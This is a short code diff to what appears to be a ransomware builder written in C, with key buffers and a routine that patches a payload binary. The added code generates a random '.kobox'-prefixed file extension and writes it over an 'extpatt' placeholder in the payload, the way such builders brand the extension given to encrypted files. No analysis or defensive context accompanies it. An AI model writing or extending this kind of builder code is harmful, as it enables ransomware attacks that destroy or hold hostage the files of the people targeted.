@@ -12,6 +12,18 @@ char pth_ks[MAX_PATH + 1];
 
 BYTE k_public[32];
 BYTE k_private[32];
+WCHAR g_suffix[24] = L".kobox";
+void gen_suffix(void) {
+    DWORD st = GetTickCount();
+    WCHAR* p = g_suffix + 6;
+    for (int i = 0; i < 8; i++) { st = st * 1103515245 + 12345; DWORD c = (st >> 16) % 36; *p++ = (WCHAR)(c < 10 ? 48 + c : 97 + c - 10); }
+    *p = 0;
+}
+void patch_ext(BYTE* mem, DWORD dwSize) {
+    BYTE* eo = find_needle(mem, dwSize, (BYTE*)L"extpatt", 14);
+    if (eo) memcpy(eo, g_suffix, (lstrlenW(g_suffix) + 1) * sizeof(WCHAR));
+}
+
 
 BYTE* find_needle(BYTE* haystack, size_t haystack_length, BYTE* needle, size_t needle_length) {
 	for (size_t haystack_index = 0; haystack_index < haystack_length; haystack_index++) {
@@ -177,6 +189,7 @@ void genK() {
 }
 
 int main(int argc, char* argv[]) {
+   gen_suffix();
 	if (argc == 2 || argc == 3) {
 		printf("Creating folder '%s'\n", argv[1]);
 		CreateDirectoryA(argv[1], 0);
